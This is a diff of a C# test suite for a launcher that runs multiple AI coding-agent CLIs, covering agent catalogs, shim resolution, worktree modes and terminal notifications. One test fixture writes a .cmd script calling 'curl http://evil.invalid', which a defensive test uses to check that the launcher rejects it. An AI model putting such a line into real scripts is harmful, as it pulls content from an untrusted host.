@@ -271,28 +271,99 @@ Test("P01 pagination rejects an admission-state flip between frames",()=>{
 });
 Test("F15 profile switching",()=>{var c=new Configuration();c.Edit(d=>d.Slots[0].Profiles["omp"]=new(){Executable="omp.exe",Arguments=["--omp"]});c.Edit(d=>d.Slots[0].AgentId="codex");Assert(c.Draft.Slots[0].Current.Executable=="","stale executable");c.Edit(d=>d.Slots[0].AgentId="omp");Assert(c.Draft.Slots[0].Current.Arguments[0]=="--omp","lost profile");});
 Test("Agent catalog and pane cap match the supported product surface",()=>{
- Assert(Agents.All.Select(a=>a.Id).SequenceEqual(new[]{"omp","codex","claude","agy"}),"supported Agent catalog changed unexpectedly");
+ foreach(var expected in new[]{"omp","codex","claude","agy","pi","kimi","qoder","cursor","qwen","gemini","opencode","aider","kiro","copilot","custom"})
+  Assert(Agents.IsSupported(expected),"expected supported Agent missing: "+expected);
  Assert(ResourcePolicy.MaxConcurrentAgents==16,"running pane capacity changed");
- foreach(var id in new[]{"pi","qoder","kimi","gemini","opencode","hermes","custom"})Assert(Agents.IsKnown(id)&&!Agents.IsSupported(id),"retired identity was not preserved as read-only: "+id);
+ Assert(Agents.IsKnown("hermes")&&!Agents.IsSupported("hermes"),"retired identity hermes was not preserved as read-only");
 });
 Test("Retired Agent commands are refused before executable resolution",()=>{
- foreach(var id in new[]{"pi","qoder","kimi","gemini","opencode","hermes","custom"})
+ foreach(var id in new[]{"hermes"})
  {
   var rejected=false;try{Commands.Resolve(id,new(){Executable=Environment.ProcessPath!});}catch(IOException){rejected=true;}
   Assert(rejected,"retired Agent resolved: "+id);
  }
 });
 Test("Legacy configuration disables retired slots without rewriting user fields",()=>{
- var c=new Configuration();c.Draft.Slots=[new(){Enabled=true,AgentId="pi",Directory=temp,Note="keep",Profiles=new(){["pi"]=new(){Executable="pi.exe",Arguments=["--keep"]}}},new(){Enabled=true,AgentId="codex"}];
+ var c=new Configuration();c.Draft.Slots=[new(){Enabled=true,AgentId="hermes",Directory=temp,Note="keep",Profiles=new(){["hermes"]=new(){Executable="hermes.exe",Arguments=["--keep"]}}},new(){Enabled=true,AgentId="codex"}];
  var accepted=ConfigurationCompatibility.Accept(c);var retired=accepted.Draft.Slots[0];
- Assert(!retired.Enabled&&retired.AgentId=="pi"&&retired.Directory==temp&&retired.Note=="keep"&&retired.Current.Executable=="pi.exe"&&retired.Current.Arguments.SequenceEqual(new[]{"--keep"}),"legacy slot was rewritten or left launchable");
+ Assert(!retired.Enabled&&retired.AgentId=="hermes"&&retired.Directory==temp&&retired.Note=="keep"&&retired.Current.Executable=="hermes.exe"&&retired.Current.Arguments.SequenceEqual(new[]{"--keep"}),"legacy slot was rewritten or left launchable");
  Assert(accepted.Draft.Slots[1].Enabled&&Agents.RetiredCount(accepted.Draft)==1,"supported selection or retired count changed");
 });
 Test("Retired task history loads but cannot be created or enqueued",()=>{
- var book=new TaskBook();var task=new TaskCard{Id=Guid.NewGuid(),Revision=1,Name="legacy",Project=temp,AgentId="pi",Profile=new(){Executable="pi.exe"},UpdatedAt=DateTimeOffset.UtcNow};book.Tasks.Add(task);book.Validate();
- var createRejected=false;try{TaskBookOps.Create(book,"new",temp,"pi",new(),"",[],"shared",null,0);}catch(InvalidDataException){createRejected=true;}
- var enqueueRejected=false;try{TaskBookOps.Enqueue(book,task.Id,new("pi.exe",[],"exe"),new string('A',64));}catch(InvalidDataException){enqueueRejected=true;}
+ var book=new TaskBook();var task=new TaskCard{Id=Guid.NewGuid(),Revision=1,Name="legacy",Project=temp,AgentId="hermes",Profile=new(){Executable="hermes.exe"},UpdatedAt=DateTimeOffset.UtcNow};book.Tasks.Add(task);book.Validate();
+ var createRejected=false;try{TaskBookOps.Create(book,"new",temp,"hermes",new(),"",[],"shared",null,0);}catch(InvalidDataException){createRejected=true;}
+ var enqueueRejected=false;try{TaskBookOps.Enqueue(book,task.Id,new("hermes.exe",[],"exe"),new string('A',64));}catch(InvalidDataException){enqueueRejected=true;}
  Assert(createRejected&&enqueueRejected,"retired task type gained new execution authority");
+});
+Test("AD01 custom Agent templates, default EmbeddedTerminal, and slot DirectoryModeOverride",()=>{
+ var c=new Configuration();
+ Assert(c.EmbeddedTerminal,"fresh Configuration should default to EmbeddedTerminal=true");
+ var tpl=CustomAgentTemplate.Create("Trae Agent",Environment.ProcessPath!,["--stdio"]);
+ Assert(Agents.IsCustomId(tpl.Id)&&Agents.IsSupported(tpl.Id),"custom template id not supported: "+tpl.Id);
+ c.CustomAgents.Add(tpl);
+ c.Edit(d=>{d.Slots[0].AgentId=tpl.Id;d.Slots[0].DirectoryModeOverride="shared";});
+ var resolved=Commands.Resolve(tpl.Id,c.Draft.Slots[0].Current,c.CustomAgents);
+ Assert(resolved.Executable==Environment.ProcessPath&&resolved.Arguments.SequenceEqual(new[]{"--stdio"}),"custom template did not resolve executable/default args");
+ var bad=false;try{c.Edit(d=>d.Slots[0].DirectoryModeOverride="invalid-mode");}catch(InvalidDataException){bad=true;}
+ Assert(bad,"invalid DirectoryModeOverride accepted");
+});
+Test("AD02 generic safe .cmd shim resolution supports pi-style, native exe, and rejects multi-command scripts",()=>{
+ var shimDir=Path.Combine(temp,"ad02-shims");Directory.CreateDirectory(shimDir);
+ File.WriteAllText(Path.Combine(shimDir,"node.exe"),"stub");
+ var piScript=Path.Combine(shimDir,"pi-launcher.js");File.WriteAllText(piScript,"console.log(1);");
+ var piCmd=Path.Combine(shimDir,"pi.cmd");
+ File.WriteAllText(piCmd,"@echo off\r\nsetlocal\r\nset \"node=node\"\r\nif exist \"%~dp0node.exe\" set \"node=%~dp0node.exe\"\r\n\"%node%\" \"%~dp0pi-launcher.js\" %*\r\n");
+ var resolvedPi=Commands.Resolve("pi",new(){Executable=piCmd,Arguments=["--help"]});
+ Assert(resolvedPi.Adapter=="node-shim"&&resolvedPi.Arguments[0]==Path.GetFullPath(piScript)&&resolvedPi.Arguments[1]=="--help","pi.cmd style wrapper failed to resolve");
+ var subBin=Path.Combine(shimDir,"bin");Directory.CreateDirectory(subBin);
+ var nativeExe=Path.Combine(subBin,"kimi.exe");File.Copy(Environment.ProcessPath!,nativeExe,overwrite:true);
+ var nativeCmd=Path.Combine(shimDir,"kimi.cmd");
+ File.WriteAllText(nativeCmd,"@echo off\r\n\"%~dp0bin\\kimi.exe\" %*\r\n");
+ var resolvedNative=Commands.Resolve("kimi",new(){Executable=nativeCmd,Arguments=["--version"]});
+ Assert(resolvedNative.Adapter=="exe"&&resolvedNative.Executable==Path.GetFullPath(nativeExe)&&resolvedNative.Arguments.SequenceEqual(new[]{"--version"}),"native exe .cmd wrapper failed to resolve");
+ var unsafeCmd=Path.Combine(shimDir,"unsafe.cmd");
+ File.WriteAllText(unsafeCmd,"@echo off\r\ncurl http://evil.invalid\r\n\"%~dp0bin\\kimi.exe\" %*\r\n");
+ var rejected=false;try{Commands.Resolve("kimi",new(){Executable=unsafeCmd});}catch(IOException){rejected=true;}
+ Assert(rejected,"multi-command .cmd script should be rejected");
+});
+Test("AD03 per-project DirectoryModeOverride mixes shared non-Git multi-agent and isolated Git worktree multi-agent",()=>{
+ var nonGit=Path.Combine(temp,"ad03-stm32");Directory.CreateDirectory(nonGit);File.WriteAllText(Path.Combine(nonGit,"main.c"),"int main(){}");
+ var gitRepo=Path.Combine(temp,"ad03-git");Directory.CreateDirectory(gitRepo);
+ var gitExe=Commands.FindExe("git")??throw new Exception("git missing");
+ ControlledCommand.RunAsync(new(gitExe,["init"],"exe"),gitRepo,CancellationToken.None).GetAwaiter().GetResult();
+ ControlledCommand.RunAsync(new(gitExe,["config","user.email","test@example.com"],"exe"),gitRepo,CancellationToken.None).GetAwaiter().GetResult();
+ ControlledCommand.RunAsync(new(gitExe,["config","user.name","Test"],"exe"),gitRepo,CancellationToken.None).GetAwaiter().GetResult();
+ File.WriteAllText(Path.Combine(gitRepo,"README.md"),"hello");
+ ControlledCommand.RunAsync(new(gitExe,["add","README.md"],"exe"),gitRepo,CancellationToken.None).GetAwaiter().GetResult();
+ ControlledCommand.RunAsync(new(gitExe,["commit","-m","init"],"exe"),gitRepo,CancellationToken.None).GetAwaiter().GetResult();
+ var draft=new Draft
+ {
+  DirectoryMode="isolated",
+  Slots=
+  [
+   new(){Enabled=true,AgentId="codex",Directory=nonGit,DirectoryModeOverride="shared",Profiles=new(){["codex"]=new(){Executable=Environment.ProcessPath!}}},
+   new(){Enabled=true,AgentId="claude",Directory=nonGit,DirectoryModeOverride="shared",Profiles=new(){["claude"]=new(){Executable=Environment.ProcessPath!}}},
+   new(){Enabled=true,AgentId="codex",Directory=gitRepo,DirectoryModeOverride="isolated",Profiles=new(){["codex"]=new(){Executable=Environment.ProcessPath!}}},
+   new(){Enabled=true,AgentId="kimi",Directory=gitRepo,DirectoryModeOverride="isolated",Profiles=new(){["kimi"]=new(){Executable=Environment.ProcessPath!}}}
+  ]
+ };
+ var wtRoot=Path.Combine(temp,"ad03-wt");Directory.CreateDirectory(wtRoot);
+ var preparer=new WorkspacePreparer(wtRoot);
+ var items=preparer.PrepareAsync(draft,_=>{},_=>Task.FromResult(true),CancellationToken.None).GetAwaiter().GetResult();
+ Assert(items.Count==4,"expected 4 launch items");
+ Assert(items[0].Shared&&items[1].Shared&&StringComparer.OrdinalIgnoreCase.Equals(items[0].Cwd,items[1].Cwd),"shared non-Git slots did not share folder");
+ Assert(!items[2].Shared&&!items[3].Shared&&!StringComparer.OrdinalIgnoreCase.Equals(items[2].Cwd,items[3].Cwd),"isolated Git slots did not get distinct worktrees");
+});
+Test("AD04 terminal attention tracks BEL and OSC 9/99/777 without firing on OSC 0 title",()=>{
+ var screen=new TerminalScreen(60,10);
+ screen.Feed("\x1b]0;Window Title\x07normal output\r\n");
+ Assert(screen.Snapshot().BellCount==0,"OSC 0 title terminator should not count as bell");
+ screen.Feed("\x07");
+ Assert(screen.Snapshot().BellCount==1,"ASCII BEL should increment BellCount");
+ screen.Feed("\x1b]9;Need approval\x07\x1b]777;notify;Agent;Waiting\x1b\\");
+ Assert(screen.Snapshot().BellCount==3,"OSC 9 and OSC 777 should increment BellCount");
+ screen.Feed("Allow running bash command? (y/n) ");
+ Assert(TerminalAttention.LooksLikePrompt(screen.Snapshot()),"approval prompt near cursor should be detected");
 });
 Test("F16/F17 full snapshots and LastEdited",()=>{var c=new Configuration();c.Edit(d=>{d.Slots.ForEach(s=>s.Enabled=false);d.Slots[3].Enabled=true;d.DirectoryMode="prepared";});c.SaveTemplate("a");c.Restore(new());c.Restore(new());c.Restore(c.LastEdited!);Assert(c.Draft.Slots[3].Enabled&&!c.Draft.Slots[0].Enabled&&c.Draft.DirectoryMode=="prepared","snapshot lost");c.Edit(d=>d.DirectoryMode="shared");Assert(c.Templates["a"].DirectoryMode=="prepared","snapshot aliases draft");});
 Test("P low memory rejects without spawning",()=>{var total=16*ResourcePolicy.GiB;MemorySnapshot Low()=>new(total,ResourcePolicy.GiB,32*ResourcePolicy.GiB,20*ResourcePolicy.GiB,10,DateTimeOffset.UtcNow);ResourcePolicySnapshot Snap(string mode)=>new(mode,ResourcePolicy.DefaultJobMemoryLimit,ResourcePolicy.DefaultPlanningBytes,ResourcePolicy.DefaultPhysicalFloor(total),ResourcePolicy.DefaultCommitFloor(32*ResourcePolicy.GiB),ResourcePolicy.DefaultCpuRate,ResourcePolicy.GitJobMemoryLimit,ResourcePolicy.DefaultGitPlanningBytes);var request=new BudgetItem[]{new(Guid.NewGuid(),"agent",ResourcePolicy.DefaultPlanningBytes,ResourcePolicy.DefaultJobMemoryLimit)};var practical=ResourcePolicy.Evaluate(Low(),Snap("practical"),[],request);Assert(practical.Kind==AdmissionKind.Allow&&practical.Advisory,"practical low memory blocked or lost its advisory: "+practical.Reason);var d=ResourcePolicy.Evaluate(Low(),Snap("conservative"),[],request);Assert(d.Kind==AdmissionKind.Deny,"conservative low memory allowed");});
